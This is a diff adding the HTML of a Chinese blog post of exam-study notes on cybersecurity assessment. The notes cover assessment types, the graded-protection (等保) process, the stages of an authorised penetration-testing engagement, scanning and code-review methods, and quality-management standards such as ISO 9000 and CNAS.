+
+    <footer class="post-footer">
+        <div class="post-eof"></div>
+      
+    </footer>
+  </article>
+</div>
+
+
+
+
+    
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/03/08/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E6%B5%8B%E8%AF%84%E6%8A%80%E6%9C%AF/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content=" | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h2 class="post-title" itemprop="name headline">
+          <a href="/2026/03/08/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E6%B5%8B%E8%AF%84%E6%8A%80%E6%9C%AF/" class="post-title-link" itemprop="url">网络安全测评技术</a>
+        </h2>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+      
+
+      <time title="创建时间：2026-03-08 22:46:52 / 修改时间：22:50:00" itemprop="dateCreated datePublished" datetime="2026-03-08T22:46:52+08:00">2026-03-08</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E8%BD%AF%E8%80%83/" itemprop="url" rel="index"><span itemprop="name">软考</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+          <h2 id="网络安全测评技术"><a href="#网络安全测评技术" class="headerlink" title="网络安全测评技术"></a>网络安全测评技术</h2><h3 id="一、-网络安全测评概况"><a href="#一、-网络安全测评概况" class="headerlink" title="一、 网络安全测评概况"></a>一、 网络安全测评概况</h3><ul>
+<li><strong>测评概念</strong>：参照一定的标准规范要求，通过一系列的技术和管理方法，获取评估对象的网络安全状况信息，对其给出相应的网络安全情况综合判定。</li>
+<li><strong>测评对象</strong>：对象通常包括信息系统的组成要素或信息系统自身。</li>
+</ul>
+<h3 id="二、-网络安全测评类型"><a href="#二、-网络安全测评类型" class="headerlink" title="二、 网络安全测评类型"></a>二、 网络安全测评类型</h3><p>网络安全测评可以从四个维度进行分类：</p>
+<p><strong>1. 按照“测评目标”分类</strong></p>
+<ul>
+<li><strong>网络信息系统安全等级测评</strong>：按照有关管理规范和技术标准，对非涉及国家秘密的网络信息系统的安全等级保护状况进行检测评估。<ul>
+<li><em>核心内容</em>：检测和评估信息系统在安全技术、安全管理等方面是否符合已确定的安全等级的要求；对于尚未符合要求的信息系统，分析和评估其潜在威胁、薄弱环节以及现有安全防护措施，综合考虑信息系统的重要性和面临的安全威胁等因素，提出相应的整改建议，并在系统整改后进行复测确认，以确保网络信息系统的安全保护措施符合相应安全等级的基本安全要求。目前，采用网络安全等级保护2.0标准。</li>
+</ul>
+</li>
+<li><strong>网络信息系统安全验收测评</strong>：根据用户申请的项目验收目标和验收范围，结合项目安全建设方案的实现目标和考核指标，对项目实施状况进行安全测试和评估，评价该项目是否满足安全验收要求中的各项安全技术指标和安全考核目标。</li>
+<li><strong>网络信息系统安全风险测评</strong>：从风险管理角度，评估系统面临的威胁以及脆弱性导致安全事件的可能性，并结合安全事件所涉及的资产价值来判断安全事件一旦发生对系统造成的影响，提出有针对性的抵御威胁的方法措施，将风险控制在可接受的范围内。<ul>
+<li><em>实施范围</em>：从技术和管理两方面进行，包括系统调查、资产分析、威胁分析、技术及管理脆弱性分析、安全功能测试、风险分析等。</li>
+</ul>
+</li>
+</ul>
+<p><strong>2. 按照“测评内容”分类</strong></p>
+<ul>
+<li><strong>技术安全测评</strong> 和 <strong>管理安全测评</strong>。</li>
+</ul>
+<p><strong>3. 按照“实施方式”分类</strong></p>
+<ul>
+<li><strong>安全功能检测</strong>：对安全功能实现状况进行评估，检查安全功能是否满足目标和设计要求（方法包含：访谈调研、现场查看、文档审查、社会工程、漏洞扫描、渗透测试、形式化分析验证）。</li>
+<li><strong>安全管理检测</strong>：检查分析管理要素及机制的安全状况（方法包含：访谈调研、现场查看、文档审查、安全基线对比、社会工程）。</li>
+<li><strong>代码安全审查</strong>：排查可能导致安全问题的编码缺陷和漏洞。</li>
+<li><strong>安全渗透测试</strong>：模拟黑客。</li>
+<li><strong>信息系统攻击测试</strong>：对应用系统的抗攻击能力进行测试（主要考察防御攻击的种类与能力）。</li>
+</ul>
+<p><strong>4. 按照“测评对象保密性”分类</strong></p>
+<ul>
+<li><strong>涉密信息系统测评</strong>：对涉密信息系统所面临的威胁及其存在的脆弱性进行分析。</li>
+<li><strong>非涉密信息系统测评</strong>：综合给出网络安全状况评估和改进建议。</li>
+</ul>
+<h3 id="三、-网络安全测评流程与内容"><a href="#三、-网络安全测评流程与内容" class="headerlink" title="三、 网络安全测评流程与内容"></a>三、 网络安全测评流程与内容</h3><p><strong>1. 等级保护测评（等保）</strong></p>
+<ul>
+<li><strong>测评内容</strong>：<ul>
+<li><strong>技术安全测评</strong>：涵盖安全物理环境、安全通信网络、安全区域边界、安全计算环境、安全管理中心。</li>
+<li><strong>管理安全测评</strong>：涵盖安全管理制度、安全管理机构、安全管理人员、安全建设管理、安全运维管理。</li>
+</ul>
+</li>
+<li><strong>测评流程</strong>：包括测评准备活动、方案编制活动、现场测评活动和报告编制活动。</li>
+</ul>
+<p><strong>2. 渗透测试（分为五个阶段）</strong></p>
+<ul>
+<li><strong>委托受理</strong>：进行前期沟通，双方签署保密协议以及网络信息系统渗透测试合同。</li>
+<li><strong>准备阶段</strong>：依据客户提供的文档资料和调查数据，编写制定网络信息系统渗透测试方案；确定测试日期、客户方配合的人员；填写网络信息系统渗透测试用户授权单。</li>
+<li><strong>实施阶段</strong>：明确项目组测试人员承担的测试项；测试完成后输出网络信息系统渗透测试报告。</li>
+<li><strong>综合评估</strong>：项目组和客户沟通测试结果，必要时进行评审；如需复测，依据网络信息系统渗透测试整改报告执行。</li>
+<li><strong>结题阶段</strong>：将过程记录进行整理；并邀请客户填写客户满意度调查表。</li>
+</ul>
+<h3 id="四、-网络安全测评技术与工具"><a href="#四、-网络安全测评技术与工具" class="headerlink" title="四、 网络安全测评技术与工具"></a>四、 网络安全测评技术与工具</h3><ul>
+<li><strong>漏洞扫描</strong>：获取测评对象的安全漏洞信息（常见工具包括：网络安全漏洞扫描器、主机安全漏洞扫描器、数据库安全漏洞扫描器、Web应用安全漏洞扫描器）。</li>
+<li><strong>安全渗透测试</strong>：模拟攻击者对测评对象进行安全攻击。按掌握信息程度分为：<ul>
+<li><strong>黑盒模型</strong></li>
+<li><strong>白盒模型</strong>：需要提供尽可能详细的测试对象信息，据此制订特殊的渗透方案，对系统进行高级别的安全测试。</li>
+<li><strong>灰盒模型</strong>：需要提供部分测试对象信息，模拟不同级别的威胁者进行渗透。</li>
+</ul>
+</li>
+<li><strong>代码安全审查</strong>：对测评对象的源代码或二进制代码进行安全符合性检查。</li>
+<li><strong>协议分析</strong>：用于检测协议的安全性。</li>
+<li><strong>性能测试</strong>：评估测评对象的性能状况，检查测评对象的承载性能压力或安全对性能的影响。</li>
+</ul>
+<h3 id="五、-网络安全测评质量管理与标准"><a href="#五、-网络安全测评质量管理与标准" class="headerlink" title="五、 网络安全测评质量管理与标准"></a>五、 网络安全测评质量管理与标准</h3><ul>
+<li><strong>管理意义</strong>：质量管理是测评可信的基础性工作。</li>
+<li><strong>管理内容</strong>：包括测评机构建立质量管理体系、测评实施人员管理、测评实施设备管理、测评实施方法管理、测评实施文件控制、测评非符合性工作控制、体系运行监督、持续改进。</li>
+<li><strong>参考标准</strong>：国际标准是 ISO 9000。</li>
+<li><strong>认证机构</strong>：中国合格评定国家认可委员会（简称 CNAS）。</li>
 </ul>
 
       
